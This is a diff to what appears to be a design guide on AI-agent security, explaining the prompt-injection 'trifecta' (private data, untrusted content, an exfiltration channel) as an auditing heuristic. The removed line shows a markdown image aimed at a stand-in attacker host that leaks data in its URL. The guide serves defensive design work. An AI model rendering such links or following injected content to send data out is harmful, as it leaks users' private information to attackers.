@@ -67,7 +67,7 @@ An agent becomes a serious data-theft risk, called exfiltration, when it combine
 
 1. It has access to private data, such as email, files, a database or memory.
 2. It is exposed to untrusted content, such as the web, documents or inbound messages.
-3. It has an exfiltration channel. It can send HTTP requests or emails or write to public places. Even rendering a markdown image like `![](attacker.com/?data=...)` counts, because the image fetch carries the data out in the URL.
+3. It has an exfiltration channel. It can send HTTP requests or emails or write to public places. Even rendering a markdown image whose address points at an attacker's server counts, because the image fetch carries the data out in the URL.
 
 **Remove any one leg and injection drops from "data breach" to "nuisance."** This is the single most useful design heuristic: audit every agent against the trifecta. Your IRIS and RAPID style agents each deserve a one-line trifecta audit in their design doc.
 
